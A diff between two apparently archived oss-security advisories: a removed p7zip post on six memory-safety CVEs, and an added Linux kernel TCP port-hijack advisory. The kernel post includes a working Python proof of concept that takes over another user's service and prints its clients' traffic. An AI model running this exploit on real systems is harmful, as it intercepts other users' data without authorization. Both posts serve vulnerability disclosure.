@@ -1,189 +1,168 @@
 X-Archive-Source: openwall-scrape
-X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/07/1
-Message-ID: <CANWMPp-+RzuABqWyaDm4S2XC2YE2q_uLjhqOM6-fJPEUHvP8xg@mail.gmail.com>
-Date: Mon, 7 Dec 2026 21:35:35 +0530
-From: Sujit Jaunjal <jaunjalsujit@...il.com>
+X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/07/3
+Message-ID: <20261207201113.10424-1-juanagusnicco@gmail.com>
+Date: Mon,  7 Dec 2026 15:11:13 -0500
+From: Juan Agustin Niccolini <juanagusnicco@...il.com>
 To: oss-security@...ts.openwall.com
-Subject: p7zip 16.02, p7zip-project 17.x and old 7-Zip: six memory-safety bugs fixed silently upstream (CVE-2026-138296, CVE-2026-139947 to CVE-2026-139951)
+Subject: CVE-2026-143532: Linux TCP port hijack by unprivileged users (4.11 to 7.4-rc3, any configuration)
 Content-Type: text/plain; charset=utf-8
 
-Hello,
+Hello everyone,
 
-7-Zip has fixed a number of memory-safety bugs over the years without
-an advisory or a CVE. p7zip 16.02, the Unix port that several
-distributions still ship, and the p7zip-project fork's 17.x releases
-never received those fixes. I compared every 7-Zip release with
-published source (16.03 to 26.06) against the p7zip 16.02 code and
-found six such bugs. VulnCheck has assigned a CVE to each. Current
-7-Zip is not affected by any of them.
+I am writing to inform you about CVE-2026-143532, a vulnerability in the
+Linux kernel TCP implementation that allows unprivileged users to hijack
+ports belonging to other users. The flaw was introduced in v4.11 (2017)
+by a performance optimization that skipped conflict checks under certain
+circumstances; the fix keeps the optimization and is available on all
+supported stable releases. A deterministic proof of concept of the
+attack is available below. All unpatched kernels are affected no matter
+the configuration they use.
 
-CVE-2026-138296  SquashFS: heap buffer overflow (write)
-  Fixed in:  21.02
-  Affected:  7-Zip < 21.02, p7zip 16.02, p7zip-project <= 17.06
+Impact
+------
+An unprivileged user, process, or sandboxed app can hijack a port in use
+by another process and get all of its traffic. No special configuration
+is needed to be vulnerable. Ports using TCP and listening on 0.0.0.0 are
+affected.
 
-CVE-2026-139947  Qcow: heap buffer overflow (write)
-  Fixed in:  21.02
-  Affected:  7-Zip < 21.02, p7zip 16.02, p7zip-project <= 17.06
+CVSS: 7.8 High - CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H
+Source: kernel CNA - https://git.kernel.org/pub/scm/linux/security/vulns.git/tree/cve/published/2026/CVE-2026-143532.cvss
 
-CVE-2026-139948  DMG: heap read before the buffer, crash on listing
-  Fixed in:  24.05
-  Affected:  7-Zip < 24.05, p7zip 16.02, p7zip-project <= 17.06
+Affected versions
+-----------------
+Introduced in: v4.11 (2017-04-30) with commit 637bc8bbe6c0a288a596edfdcdd5657c72a848db
+Fixed in: v7.4-rc4 (2026-11-22) with commit f675070191f202010b010160b509a543dd232ae6
+The fix is available in the following stable releases: 6.1.194, 6.6.164, 6.12.121, 6.18.67, and 7.3.8
 
-CVE-2026-139949  VHD: NULL pointer dereference (needs two files)
-  Fixed in:  23.01
-  Affected:  7-Zip < 23.01, p7zip 16.02, p7zip-project <= 17.06
+Source: kernel CNA - https://lore.kernel.org/linux-cve-announce/2026120708-CVE-2026-143532-876d@gregkh/
 
-CVE-2026-139950  HFS+: heap buffer over-read into file metadata
-  Fixed in:  16.03
-  Affected:  7-Zip < 16.03, p7zip 16.02, p7zip-project 17.01
+Mitigation
+----------
+There is no general mitigation for this issue that can be applied
+without side effects. Restricting unprivileged port binding or limiting
+which ports each service may bind can prevent exploitation, but it
+requires configuration specific to each system and may affect existing
+services. Updating the kernel is the recommended fix.
 
-CVE-2026-139951  PE: small heap buffer over-read into version.txt
-  Fixed in:  17.00
-  Affected:  7-Zip < 17.00, p7zip 16.02, p7zip-project 17.01
+Bug summary
+-----------
+When a program binds a TCP port, the kernel checks the new socket
+against every socket already using that port and refuses it if they
+would conflict. To make this faster, the kernel remembers one socket on
+the port that already passed the check, and lets later SO_REUSEPORT
+sockets that resemble it skip the check entirely. That shortcut ignores
+two socket options that decide whether sockets conflict: binding to a
+network interface (SO_BINDTODEVICE) and IPv6-only mode (IPV6_V6ONLY).
 
-"Fixed in" is the first 7-Zip release with published source that has
-the fix. The 19.02 to 21.01 alphas, 23.00, 24.01 and 24.03 have no
-published source that I could find, so the SquashFS, Qcow, VHD and DMG
-fixes may be slightly older. All six formats are detected by
-signature, so any file handed to "7z l", "7z t" or "7z x" can reach
-the code.
+An attacker first binds a socket that does not conflict with the victim,
+for example an IPv6-only socket on the same port as a service listening
+on 0.0.0.0. The kernel accepts it and remembers it. The attacker then
+binds a second socket that does conflict with the victim, and the kernel
+accepts it without checking because it resembles the first one. The
+attacker is now listening on the victim's address and port. By also
+setting options that make its socket a better match for incoming
+connections (SO_BINDTODEVICE and SO_INCOMING_CPU), it receives all the
+victim's new connections.
 
-Details
+Proof of Concept
+----------------
+The script below takes over a TCP service listening on 0.0.0.0 and
+prints what its clients send to it. It needs no privileges, and the
+service it steals from keeps running: it is never stopped, restarted, or
+sent an error. On a fixed kernel the script exits reporting that the
+bind was refused.
 
-CVE-2026-138296 (SquashFS). CHandler::ReadBlock() in
-CPP/7zip/Archive/SquashfsHandler.cpp reads an uncompressed fragment
-into _cachedBlock, a heap buffer of one block, with a size taken from
-the archive and no bound. The only size check (GetPackSize) is skipped
-when a file's data starts at a non-zero offset inside the fragment. A
-crafted image overflows the buffer with a length and bytes chosen by
-the file. Under Valgrind on Ubuntu 22.04's p7zip-full, the overflow is
-followed by an 8-byte write to an address taken from the archive.
+#!/usr/bin/env python3
+# SPDX-License-Identifier: MIT
+# Copyright (c) 2026 Juan Agustin Niccolini <juanagusnicco@...il.com>
+#
+# CVE-2026-143532 proof of concept: take over another user's TCP service
+# listening on 0.0.0.0 and print what its clients send.
+#
+# Set TARGET_PORT to the port of the service to take over, then:
+#
+#   python3 poc.py
+#
+# Needs no privileges. The service keeps running and is never restarted.
+import errno, os, select, socket, sys
 
-CVE-2026-139947 (Qcow). CHandler::Read() in
-CPP/7zip/Archive/QcowHandler.cpp caches the compressed data of the
-last compressed cluster. When the next compressed cluster starts
-inside that cached data and is shorter than it, dataSize - _comprSize
-wraps around and the rest of the file is read into the cache past its
-end. The file controls the length and the bytes. On Ubuntu 22.04,
-p7zip-full segfaults on a 10 KB image on arm64 and corrupts the heap
-on amd64.
+TARGET_PORT = 3306
 
-CVE-2026-139948 (DMG). CFile::Parse() in
-CPP/7zip/Archive/DmgHandler.cpp never requires the block table of a
-partition to start at offset 0. CInStream::Read() then copies from
-before the start of a heap buffer, at a distance taken from the file.
-7-Zip opens the main partition as a nested archive, so listing the
-file is enough; a large distance crashes 7z. Confirmed under Valgrind
-on Ubuntu's 7zip 21.07 and 23.01 and on p7zip 16.02.
+SO_INCOMING_CPU = 49
 
-CVE-2026-139949 (VHD). A differencing disk reads unallocated blocks
-from its parent through the parent's CHandler::Read() in
-CPP/7zip/Archive/VhdHandler.cpp, which always indexes the block
-allocation table. A fixed-size parent has no such table, so opening a
-differencing VHD whose parent is a fixed VHD dereferences NULL and
-crashes. Denial of service only, and the child and parent must be side
-by side.
+# 1. Bind a socket that does not conflict with the victim: IPv6-only,
+#    so it shares no address with a service on 0.0.0.0. The kernel
+#    checks it, admits it, and remembers it as the port's cached socket.
+seed = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+seed.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 1)
+seed.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1)
+try:
+    seed.bind(("::", TARGET_PORT))
+except OSError as e:
+    if e.errno == errno.EACCES:
+        sys.exit(f"port {TARGET_PORT} is a privileged port, which this "
+                 f"does not reach")
+    sys.exit(f"the seed bind was refused ({e.strerror}): the service on "
+             f"port {TARGET_PORT} listens on IPv6 as well, so it does not "
+             f"have the shape this attack needs")
 
-CVE-2026-139950 (HFS+). CDatabase::LoadCatalog() in
-CPP/7zip/Archive/HfsHandler.cpp tests the start offset of a catalog
-record twice and never its end offset. A record in the last catalog
-node is parsed from past the end of the heap buffer, and those bytes
-appear as file sizes and other metadata in the listing.
+# 2. Sockets that do conflict: dual-stack, so they cover the victim's
+#    0.0.0.0. The kernel admits them without any check because they resemble
+#    the seed. One per interface and CPU: being bound to the interface a
+#    connection arrives on, and to the CPU that handles it, makes them a
+#    better match for it than the victim's socket.
+listeners = []
+for _, ifname in socket.if_nameindex():
+    for cpu in range(os.cpu_count()):
+        s = socket.socket(socket.AF_INET6, socket.SOCK_STREAM)
+        s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, 0)
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEPORT, 1)
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_BINDTODEVICE,
+                     ifname.encode())
+        s.setsockopt(socket.SOL_SOCKET, SO_INCOMING_CPU, cpu)
+        try:
+            s.bind(("::", TARGET_PORT))
+            s.listen(128)
+        except OSError as e:
+            sys.exit(f"bind refused ({e.strerror}): this kernel is fixed")
+        listeners.append(s)
+print(f"listening on port {TARGET_PORT} as uid {os.getuid()} with "
+      f"{len(listeners)} sockets", flush=True)
 
-CVE-2026-139951 (PE). CVersionBlock::Parse() in
-CPP/7zip/Archive/PeHandler.cpp accepts a version resource block
-shorter than its 6-byte header. The key name is then measured with a
-wrapped limit and read past the end of the .rsrc buffer, and the bytes
-read are copied into the version.txt item. On glibc only a few bytes
-leak. Low severity.
+# 3. Print the hijacked traffic.
+while True:
+    for s in select.select(listeners, [], [])[0]:
+        conn, peer = s.accept()
+        conn.settimeout(2)
+        try:
+            data = conn.recv(4096)
+        except OSError:
+            data = b""
+        print(f"from {peer[0]}:{peer[1]}: {data!r}", flush=True)
+        conn.close()
 
-Affected, verified with stock packages:
-- p7zip-full in Ubuntu 22.04 (16.02+dfsg-8, arm64 and amd64), 20.04
-(16.02+dfsg-7build1) and 18.04 (16.02+dfsg-6): all six.
-- 7zip in Ubuntu 22.04 (21.07+dfsg-4): CVE-2026-139948 and CVE-2026-139949.
-- 7zip in Ubuntu 24.04 (23.01+dfsg-11): CVE-2026-139948. Ubuntu
-24.04's p7zip is a transitional package for this 7zip.
-- p7zip-project v17.06 built from the release tarball:
-CVE-2026-138296, CVE-2026-139947, CVE-2026-139948 and CVE-2026-139949.
-- Debian 11 without its 7-Zip-based security update (p7zip
-16.02+dfsg-8): checked for CVE-2026-138296 and CVE-2026-139950.
+Timeline and credit
+-------------------
+2026-11-06  Bug found
+2026-11-11  Fix posted publicly to netdev
+2026-11-16  Fix applied to net.git
+2026-11-22  Fix released in v7.4-rc4
+2026-12-06  Fix released in 6.1.194, 6.6.164, 6.12.121, 6.18.67 and 7.3.8
+2026-12-07  CVE-2026-143532 assigned
 
-Affected by version (per repology.org; not individually tested):
-- p7zip 16.02: Fedora 39 to 43, EPEL 7/8/9, openSUSE Leap 15.5/15.6,
-openEuler 20.03 to 25.03, MacPorts, pkgsrc.
-- p7zip-project 17.05/17.06: Homebrew, Nix, MSYS2, OpenMandriva, KaOS,
-openmamba, PCLinuxOS, OpenIndiana.
+Found and fixed by Juan Agustin Niccolini. Thanks to Eric Dumazet and
+Kuniyuki Iwashima for reviewing the fix.
 
-Not affected:
-- 7-Zip 24.05 and later, including the 7zip packages in Ubuntu 25.10 and later.
-- Debian 11 and 12 with current security updates (p7zip there is built
-from 7-Zip 25/26).
+References
+----------
+A technical writeup is available here: https://agus.red/writeups/tcp-port-hijack/
 
-Fixes. Each is a backport of the upstream change, and all are attached:
-- DEP-3 patches for p7zip 16.02, one per CVE plus the HFS fix below,
-with a series file. Applied together and built on the Debian
-16.02+dfsg source, every crafted file is rejected or read correctly,
-the control files still work, and Valgrind reports no errors.
-- git format-patch for the p7zip-project p7zip17 branch (SquashFS,
-Qcow, DMG, VHD), tested on v17.06. The fork's master already has the
-SquashFS and Qcow fixes but still needs DMG and VHD.
+The fix is available here: https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=f675070191f202010b010160b509a543dd232ae6
 
-Related issues, no CVE requested:
-- An HFS+ NULL pointer dereference on an empty catalog fork, reported
-publicly by Yu Han in 2019
-(https://sourceforge.net/p/sevenzip/bugs/2217/), still crashes p7zip
-16.02. The patch set includes the 7-Zip 17.00 fix, credited to Yu Han.
-- Three lower-severity DMG issues fixed in 17.00 and 24.05: a mish
-block length that is not checked (about 150 bytes over-read), a short
-resource-map footer read past its end, and a 32-bit size wrap that
-leads to a 4.3 GB reservation.
-- p7zip 16.02 also contains the vulnerable code of CVE-2026-48104 and,
-on 32-bit builds, CVE-2026-48092. Their records name only 7-Zip, so
-distributions may not track them against p7zip.
+I am happy to answer any questions. You may reply to this email or
+email in private if preferred.
 
-Workaround: don't run p7zip 16.02 or 17.x on untrusted files. Use a
-current 7zip package, or force the expected format with -t<type>.
-
-Timeline:
-2016-09-28  7-Zip 16.03 fixes the HFS+ bug (no advisory)
-2017-04-29  7-Zip 17.00 fixes the PE bug (no advisory)
-2021-05-06  7-Zip 21.02 alpha fixes the SquashFS and Qcow bugs (no advisory)
-2023-06-20  7-Zip 23.01 fixes the VHD bug (no advisory)
-2024-05-14  7-Zip 24.05 fixes the DMG bug (no advisory)
-2026-11-28  SquashFS bug reported to Ubuntu Security; CVE requested from
-            VulnCheck; p7zip-project maintainers asked for a private
-            channel (https://github.com/p7zip-project/p7zip/issues/266)
-2026-11-28  CVE-2026-138296 reserved by VulnCheck
-2026-11-29  7-Zip's author notified privately (current 7-Zip is not
-            affected); p7zip-project maintainers emailed the report and
-            patch
-2026-11-29  the other five reported to 7-Zip's author, Ubuntu Security and
-            the p7zip-project maintainers, with patches; CVEs requested
-2026-11-30  CVE-2026-139947 to CVE-2026-139951 reserved by VulnCheck
-2026-12-07  public (this post)
-
-Credit: Sujit Jaunjal
-
-Download attachment "squashfs-uncompressed-fragment-bound.patch" of type "application/x-patch" (1219 bytes)
-
-Download attachment "dmg-block-table-start.patch" of type "application/x-patch" (1423 bytes)
-
-Download attachment "qcow-compressed-cache-read.patch" of type "application/x-patch" (2516 bytes)
-
-Download attachment "hfs-catalog-record-end-offset.patch" of type "application/x-patch" (1092 bytes)
-
-Download attachment "vhd-fixed-parent-read.patch" of type "application/x-patch" (2278 bytes)
-
-Download attachment "p7zip17-0002-Qcow-do-not-read-compressed-data-that-is-already-cac.patch" of type "application/x-patch" (2899 bytes)
-
-Download attachment "hfs-empty-catalog-null-deref.patch" of type "application/x-patch" (1022 bytes)
-
-Download attachment "pe-version-block-min-length.patch" of type "application/x-patch" (1133 bytes)
-
-Download attachment "series" of type "application/octet-stream" (237 bytes)
-
-Download attachment "p7zip17-0001-SquashFS-bound-uncompressed-block-size-in-CHandler-R.patch" of type "application/x-patch" (1405 bytes)
-
-Download attachment "p7zip17-0003-DMG-require-the-block-table-to-start-at-offset-0.patch" of type "application/x-patch" (1705 bytes)
-
-Download attachment "p7zip17-0004-VHD-read-fixed-parent-disks-without-the-block-table.patch" of type "application/x-patch" (2518 bytes)
+Best,
+Juan Agustin Niccolini
+juanagusnicco@...il.com
+https://agus.red
